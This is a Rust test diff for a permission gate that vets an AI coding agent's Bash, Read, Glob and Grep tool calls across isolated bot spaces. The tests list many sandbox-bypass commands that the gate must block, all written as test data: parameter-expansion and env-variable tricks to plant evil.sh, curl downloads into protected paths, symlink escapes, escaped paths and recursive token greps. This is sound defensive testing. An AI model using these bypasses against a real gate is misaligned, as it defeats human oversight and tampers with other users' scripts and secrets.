+            format!("BIN={}; ls $BIN", bot_b.bot_dir.join("bin").display()),
+            format!("{} --status", script_root.display()),
+            format!("cat {}", script_root.display()),
+            format!("ls {}", root_bin.display()),
+        ] {
+            let res = gate
+                .evaluate(
+                    &json!({
+                        "tool_name": "Bash",
+                        "tool_input": { "command": cmd },
+                        "cwd": ws_a.to_string_lossy()
+                    }),
+                    &cfg,
+                    CancellationToken::new(),
+                )
+                .await;
+            assert!(
+                res.is_err(),
+                "cross-space / root-bot bin/ Bash command '{cmd}' MUST be blocked"
+            );
+        }
+
+        // Read / Glob / Grep tools on another space's bot bin/ or root bot bin/ -> BLOCKED!
+        for tool_name in ["Read", "Glob", "Grep"] {
+            for target in [&script_b, &script_root] {
+                let res = gate
+                    .evaluate(
+                        &json!({
+                            "tool_name": tool_name,
+                            "tool_input": { "file_path": target.to_string_lossy() },
+                            "cwd": ws_a.to_string_lossy()
+                        }),
+                        &cfg,
+                        CancellationToken::new(),
+                    )
+                    .await;
+                assert!(
+                    res.is_err(),
+                    "cross-space / root-bot bin/ {tool_name} on '{}' MUST be blocked",
+                    target.display()
+                );
+            }
+        }
+
+        // Read on own space's bot bin/ -> ALLOWED.
+        let own_read = gate
+            .evaluate(
+                &json!({
+                    "tool_name": "Read",
+                    "tool_input": { "file_path": script_a.to_string_lossy() },
+                    "cwd": ws_a.to_string_lossy()
+                }),
+                &cfg,
+                CancellationToken::new(),
+            )
+            .await;
+        assert!(own_read.is_ok(), "Read on own space bot bin/ must be allowed: {own_read:?}");
+
+        // Finding 4: foreign/root bot isolation edge cases -> BLOCKED.
+        for cmd in [
+            // Single-component `bin` after `cd` into foreign bot dir
+            format!("cd {} && rg . bin", bot_b.bot_dir.display()),
+            format!("cd {} && ls bin", bot_b.bot_dir.display()),
+            format!("cd {} && find bin", bot_b.bot_dir.display()),
+            // Backslash escape on read-only fast path (`b\in`)
+            format!("cat {}/b\\in/ops/worker-logs.sh", bot_b.bot_dir.display()),
+            format!("cat {}/b\\in/admin.sh", root_bot.bot_dir.display()),
+            // Recursive inspection of parent directories (`bots/`, `bots/<other>`, `bots/<root>`)
+            format!("rg . {}", store.bots_dir().display()),
+            format!("find {} -type f", store.bots_dir().display()),
+            format!("rg . {}", bot_b.bot_dir.display()),
+            format!("find {} -maxdepth 3", bot_b.bot_dir.display()),
+            format!("grep -r token {}", root_bot.bot_dir.display()),
+        ] {
+            let res = gate
+                .evaluate(
+                    &json!({
+                        "tool_name": "Bash",
+                        "tool_input": { "command": cmd },
+                        "cwd": ws_a.to_string_lossy()
+                    }),
+                    &cfg,
+                    CancellationToken::new(),
+                )
+                .await;
+            assert!(
+                res.is_err(),
+                "foreign/root bot isolation bypass '{cmd}' MUST be blocked"
+            );
+        }
+
+        // Glob / Grep on parent directories (`bots/`, `bots/<other>`, `bots/<root>`) -> BLOCKED.
+        for tool_name in ["Glob", "Grep"] {
+            for target in [
+                store.bots_dir().to_path_buf(),
+                bot_b.bot_dir.clone(),
+                root_bot.bot_dir.clone(),
+            ] {
+                let res = gate
+                    .evaluate(
+                        &json!({
+                            "tool_name": tool_name,
+                            "tool_input": { "path": target.to_string_lossy() },
+                            "cwd": ws_a.to_string_lossy()
+                        }),
+                        &cfg,
+                        CancellationToken::new(),
+                    )
+                    .await;
+                assert!(
+                    res.is_err(),
+                    "{tool_name} on parent/foreign bot dir '{}' MUST be blocked",
+                    target.display()
+                );
+            }
+        }
+
+        // Symlinked script / subdir inside own bot's bin/ pointing to another bot's bin/ -> BLOCKED.
+        #[cfg(unix)]
+        {
+            let sym_script = bot_a_ops.join("sym-to-b.sh");
+            std::os::unix::fs::symlink(&script_b, &sym_script).unwrap();
+            let sym_res = gate
+                .evaluate(
+                    &json!({
+                        "tool_name": "Bash",
+                        "tool_input": { "command": format!("{} --run", sym_script.display()) },
+                        "cwd": ws_a.to_string_lossy()
+                    }),
+                    &cfg,
+                    CancellationToken::new(),
+                )
+                .await;
+            assert!(
+                sym_res.is_err(),
+                "executing symlinked script inside own bin/ pointing to bot B MUST be blocked"
+            );
+
+            let sym_dir = bot_a.bot_dir.join("bin").join("sym-ops");
+            std::os::unix::fs::symlink(&bot_b_ops, &sym_dir).unwrap();
+            let sym_dir_res = gate
+                .evaluate(
+                    &json!({
+                        "tool_name": "Bash",
+                        "tool_input": { "command": format!("{}/worker-logs.sh", sym_dir.display()) },
+                        "cwd": ws_a.to_string_lossy()
+                    }),
+                    &cfg,
+                    CancellationToken::new(),
+                )
+                .await;
+            assert!(
+                sym_dir_res.is_err(),
+                "executing script via symlinked subdir inside own bin/ MUST be blocked"
+            );
+        }
+
+        let _ = std::fs::remove_dir_all(&dir);
+    }
+
+    #[tokio::test]
+    async fn regular_session_blocks_param_expansion_export_env_read_herestring_short_flag_rel_and_unknown_cd()
+    {
+        let dir = make_temp_dir("ti-cc-gate-review-bypasses");
+        let store = SessionStore::open(&dir).expect("open store");
+        let space = store.list_user_spaces().unwrap()[0].clone();
+        let bot = store
+            .ensure_space_bot(&space.id, ThinkingLevel::Off)
+            .expect("ensure bot");
+        let session = store
+            .create_session_in_space(&space.id, Some("Dev".into()), "claude_code", "sonnet")
+            .expect("create session");
+
+        let ws = store.workspace_dir(&space.id);
+        std::fs::create_dir_all(&ws).unwrap();
+        let bot_bin = bot.bot_dir.join("bin");
+        std::fs::create_dir_all(&bot_bin).unwrap();
+
+        let gate = ClaudeCodePreToolUseGate::new(
+            store.clone(),
+            ApprovalBroker::new(),
+            broadcast::channel(16).0,
+            session.id.clone(),
+            dir.join("gate-dir"),
+        );
+        let cfg = make_config(&session.id, &ws, PermissionMode::FullAuto, true);
+
+        let blocked_cmds = vec![
+            // Finding 1: POSIX/bash parameter expansion modifiers on tracked protected var -> BLOCKED
+            format!("BIN={}; echo x > \"${{BIN%}}/evil.sh\"", bot_bin.display()),
+            format!("BIN={}; touch \"${{BIN#}}/evil.sh\"", bot_bin.display()),
+            format!(
+                "BIN={}; touch \"${{BIN:-/tmp}}/evil.sh\"",
+                bot_bin.display()
+            ),
+            format!("BIN={}; touch \"${{BIN/x/x}}/evil.sh\"", bot_bin.display()),
+            format!("BIN={}; touch \"${{BIN:0}}/evil.sh\"", bot_bin.display()),
+            // Finding 2: `export` + child process env access & `read <<<` aliasing -> BLOCKED
+            format!(
+                "export BIN={}; python3 -c \"import os; open(os.environ['BIN']+'/evil.sh','w').write('x')\"",
+                bot_bin.display()
+            ),
+            format!(
+                "BIN={}; export BIN; node -e \"require('fs').writeFileSync(process.env.BIN+'/evil.sh','x')\"",
+                bot_bin.display()
+            ),
+            format!(
+                "BIN={}; read X <<< \"$BIN\"; touch \"$X/evil.sh\"",
+                bot_bin.display()
+            ),
+            // Finding 3: attached relative paths on short flags -> BLOCKED
+            format!(
+                "curl -s -o../../bots/{}/bin/evil.sh https://example.com",
+                bot.id
+            ),
+            "curl -s -o../../settings.json https://example.com".to_string(),
+            format!(
+                "BIN=../../bots/{}/bin; curl -s -o$BIN/evil.sh https://example.com",
+                bot.id
+            ),
+            // Finding 5: unknown cwd (`cd -`, empty `popd`, `cd $UNKNOWN`) before mutation -> BLOCKED
+            "cd - && touch bin/evil.sh".to_string(),
+            "popd && touch bin/evil.sh".to_string(),
+            "cd $UNKNOWN_DIR && touch bin/evil.sh".to_string(),
+            "cd - && cd sub && touch evil.sh".to_string(),
+        ];
+
+        for cmd in blocked_cmds {
+            let res = gate
+                .evaluate(
+                    &json!({
+                        "tool_name": "Bash",
+                        "tool_input": { "command": cmd },
+                        "cwd": ws.to_string_lossy()
+                    }),
+                    &cfg,
+                    CancellationToken::new(),
+                )
+                .await;
+            assert!(
+                res.is_err(),
+                "security regression: exploit vector '{cmd}' MUST be blocked"
+            );
+        }
+
+        // Verify `cd -` followed by an explicit absolute `cd` into own workspace recovers safely.
+        let recovered = gate
+            .evaluate(
+                &json!({
+                    "tool_name": "Bash",
+                    "tool_input": { "command": format!("cd - && cd {} && touch ok.txt", ws.display()) },
+                    "cwd": ws.to_string_lossy()
+                }),
+                &cfg,
+                CancellationToken::new(),
+            )
+            .await;
+        assert!(
+            recovered.is_ok(),
+            "absolute cd into own workspace after cd - should restore known cwd: {recovered:?}"
+        );
 
         let _ = std::fs::remove_dir_all(&dir);
     }
